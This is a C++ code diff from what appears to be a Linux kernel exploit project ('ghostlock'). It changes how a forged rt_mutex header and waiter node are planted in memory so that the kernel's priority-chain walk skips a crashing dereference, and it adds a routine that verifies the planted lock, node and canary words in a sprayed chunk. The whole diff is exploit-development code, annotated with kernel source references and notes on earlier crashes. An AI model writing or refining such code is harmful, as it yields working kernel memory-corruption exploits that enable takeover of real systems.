@@ -123,10 +123,24 @@ namespace ghostlock::memory {
          * __ARCH_SPIN_LOCK_UNLOCKED { .val = 0 }; _Q_LOCKED_VAL = 1). The
          * 8-byte store also clears the pad to +0x08. */
         if (!span_store64(header, 0x00, 0)) return false;
-        /* rb_root_cached: rb_root.rb_node and rb_leftmost = the single node
-         * (single-node tree => leftmost == root). */
+        /* rb_root.rb_node = the sentinel node: the tree is NEVER empty, so
+         * rt_mutex_enqueue (rtmutex.c:272-292) always descends past it and
+         * (with the sentinel's kRtMutexSentinelPrio) always inserts the
+         * requeued waiter RIGHT - see the kRtMutexSentinelPrio contract. */
         if (!span_store64(header, 0x08, spec.waiter_node)) return false;
-        if (!span_store64(header, 0x10, spec.waiter_node)) return false;
+        /* pass6.7 (DIAGNOSIS12 §4): rb_leftmost = 0 - the EMPTY cache. The
+         * walk's prerequeue snapshot (rtmutex.c:660) calls rt_mutex_top_waiter
+         * (rtmutex_common.h:53-62) which returns NULL with ZERO dereferences
+         * when rb_leftmost is NULL (the kernel's own `if (leftmost)` - the
+         * cbz that skips the faulting +0x38 load in the pass6.6 Code:
+         * window). Together with the sentinel prio this also keeps
+         * rb_leftmost empty forever: the requeue inserts right and
+         * rb_insert_color_cached (rbtree.h:135-140) only writes it on a
+         * leftmost insert. The pass6.6 layout pointed rb_leftmost at the
+         * sentinel and the walk's requeue moved it onto the kernel-stack
+         * node - the pointer every later top_waiter consumed. */
+        if (!span_store64(header, 0x10, 0)) return false;
+
         /* owner: 0 takes rt_mutex_adjust_prio_chain's [9] clean exit right
          * after the requeue (DIAGNOSIS10 §2). */
         return span_store64(header, 0x18, spec.owner);
@@ -301,6 +315,75 @@ namespace ghostlock::memory {
             if (got != want) return {off, "canary", false};
         }
         return ok;
+    }
+
+    std::size_t rt_mutex_plant_diffs(
+            std::span<const std::byte> chunk, const RtMutexPlantSpec &spec,
+            RtMutexPlantDiff *out, std::size_t cap) noexcept {
+        std::size_t n = 0;
+        const auto push = [&](const char *field, std::size_t off,
+                              std::uint64_t want, std::uint64_t got) {
+            if (out != nullptr && n < cap) out[n] = {field, off, want, got};
+            n++;
+        };
+        if (chunk.size() < kRtMutexChunkMask) {
+            push("chunk", 0, 0, chunk.size());
+            return n;
+        }
+        /* 1. the lock header window (header + canary tail) - word view */
+        const std::size_t lock_off =
+                plant_buf_off(spec.lock_va - spec.page_base, spec.payload_delta);
+        unsigned char exp[0x40] = {};
+        const RtMutexHeaderSpec header{spec.header_node, 0};
+        (void) build_rt_mutex_header(
+                {reinterpret_cast<std::byte *>(exp), kRtMutexHeaderBytes},
+                header);
+        for (std::size_t k = kRtMutexHeaderBytes; k < 0x40; k += 8) {
+            const std::uint64_t c =
+                    rt_mutex_canary(plant_page_off(lock_off + k,
+                                                   spec.payload_delta));
+            std::memcpy(exp + k, &c, 8);
+        }
+        if (lock_off + 0x40 <= chunk.size()) {
+            for (std::size_t k = 0; k < 0x40; k += 8) {
+                std::uint64_t want = 0, got = 0;
+                std::memcpy(&want, exp + k, 8);
+                std::memcpy(&got, chunk.data() + lock_off + k, 8);
+                if (want != got) push("lock_header", lock_off + k, want, got);
+            }
+        } else {
+            push("lock_header", lock_off, 0, 1);
+        }
+        /* 2. the planted node window */
+        if (spec.node_va != 0) {
+            unsigned char nexp[kRtMutexWaiterNodeBytes] = {};
+            const RtMutexWaiterSpec node{spec.node_va, spec.lock_va,
+                                         spec.task_va, spec.prio};
+            (void) build_rt_mutex_waiter_node(
+                    {reinterpret_cast<std::byte *>(nexp), sizeof nexp}, node);
+            const std::size_t node_off =
+                    plant_buf_off(spec.node_va - spec.page_base,
+                                  spec.payload_delta);
+            for (std::size_t k = 0; k < sizeof nexp; k += 8) {
+                std::uint64_t want = 0, got = 0;
+                std::memcpy(&want, nexp + k, 8);
+                std::memcpy(&got, chunk.data() + node_off + k, 8);
+                if (want != got) push("waiter_node", node_off + k, want, got);
+            }
+        }
+        /* 3. the canary surface (every unowned word) */
+        for (std::size_t off = 0; off + 8 <= chunk.size(); off += 8) {
+            if (plant_excluded(off) ||
+                plant_owned_window(off, spec.payload_delta)) {
+                continue;
+            }
+            std::uint64_t want =
+                    rt_mutex_canary(plant_page_off(off, spec.payload_delta));
+            std::uint64_t got = 0;
+            std::memcpy(&got, chunk.data() + off, 8);
+            if (got != want) push("canary", off, want, got);
+        }
+        return n;
     }
 
     int32_t payload_builder_fixed_vector_test(void) {
